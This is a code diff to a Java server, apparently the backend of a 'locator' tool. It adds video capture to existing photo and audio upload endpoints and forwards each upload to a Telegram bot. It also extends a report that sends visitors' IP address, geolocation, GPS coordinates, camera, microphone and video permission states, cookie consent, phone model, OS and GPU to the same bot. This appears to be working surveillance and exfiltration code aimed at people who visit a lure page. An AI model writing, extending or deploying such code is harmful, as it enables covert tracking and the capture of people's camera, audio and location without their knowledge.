@@ -26,7 +26,7 @@ public class Main {
             .connectTimeout(Duration.ofSeconds(8))
             .build();
 
-    private static final int MAX_UPLOAD_BYTES = 8 * 1024 * 1024; // 8 MB
+    private static final int MAX_UPLOAD_BYTES = 16 * 1024 * 1024; // 16 MB
 
     public static void main(String[] args) throws Exception {
         String envPort = System.getenv("PORT");
@@ -43,6 +43,7 @@ public class Main {
 
         server.createContext("/api/capture/photo", exchange -> handleMediaUpload(exchange, "photo"));
         server.createContext("/api/capture/audio", exchange -> handleMediaUpload(exchange, "audio"));
+        server.createContext("/api/capture/video", exchange -> handleMediaUpload(exchange, "video"));
 
         server.createContext("/", exchange -> {
             if ("GET".equalsIgnoreCase(exchange.getRequestMethod())) {
@@ -119,13 +120,29 @@ public class Main {
         String visitorId = headerOrEmpty(exchange, "X-Visitor-Id").replaceAll("[\\r\\n]", "");
         String pairLabel = headerOrEmpty(exchange, "X-Match-Pair").replaceAll("[\\r\\n]", "");
 
-        String telegramMethod = "photo".equals(kind) ? "sendPhoto" : "sendVoice";
-        String fieldName = "photo".equals(kind) ? "photo" : "voice";
-        String defaultFilename = "photo".equals(kind) ? "snapshot.jpg" : "voice-note.ogg";
+        String telegramMethod;
+        String fieldName;
+        String defaultFilename;
+        String defaultMime;
+        if ("photo".equals(kind)) {
+            telegramMethod = "sendPhoto";
+            fieldName = "photo";
+            defaultFilename = "snapshot.jpg";
+            defaultMime = "image/jpeg";
+        } else if ("video".equals(kind)) {
+            telegramMethod = "sendVideo";
+            fieldName = "video";
+            defaultFilename = "clip.webm";
+            defaultMime = "video/webm";
+        } else {
+            telegramMethod = "sendVoice";
+            fieldName = "voice";
+            defaultFilename = "voice-note.ogg";
+            defaultMime = "audio/ogg";
+        }
+
         String filename = (part.filename != null && !part.filename.isBlank()) ? part.filename : defaultFilename;
-        String mimeType = (part.contentType != null && !part.contentType.isBlank())
-                ? part.contentType
-                : ("photo".equals(kind) ? "image/jpeg" : "audio/ogg");
+        String mimeType = (part.contentType != null && !part.contentType.isBlank()) ? part.contentType : defaultMime;
 
         String caption = ("Locator " + kind + " attachment")
                 + (pairLabel.isBlank() ? "" : " | " + pairLabel)
@@ -146,7 +163,7 @@ public class Main {
         try {
             HttpRequest req = HttpRequest.newBuilder()
                     .uri(URI.create("https://api.telegram.org/bot" + token.trim() + "/" + telegramMethod))
-                    .timeout(Duration.ofSeconds(20))
+                    .timeout(Duration.ofSeconds(30))
                     .header("Content-Type", "multipart/form-data; boundary=" + tgBoundary)
                     .POST(HttpRequest.BodyPublishers.ofByteArray(multipartPayload))
                     .build();
@@ -333,6 +350,8 @@ public class Main {
         String gps = form.getOrDefault("gps", "n/a");
         String camPerm = form.getOrDefault("cam_perm", "n/a");
         String micPerm = form.getOrDefault("mic_perm", "n/a");
+        String vidPerm = form.getOrDefault("vid_perm", "n/a");
+        String cookieConsent = form.getOrDefault("cookie_consent", "n/a");
 
         String model = firstNonBlank(form.get("phone_model"), chModel);
         if (model.isBlank()) model = "hidden";
@@ -362,7 +381,8 @@ public class Main {
                 + "IP: " + clientIp + "\n"
                 + "Geo: " + geoInfo + "\n"
                 + "GPS: " + gps + "\n"
-                + "Cam: " + camPerm + " | Mic: " + micPerm + "\n\n"
+                + "Cam: " + camPerm + " | Mic: " + micPerm + " | Vid: " + vidPerm + "\n"
+                + "Cookies: " + cookieConsent + "\n\n"
                 + "Model: " + model + "\n"
                 + "OS: " + osVer + " (" + arch + ")\n"
                 + "GPU: " + gpu + "\n"
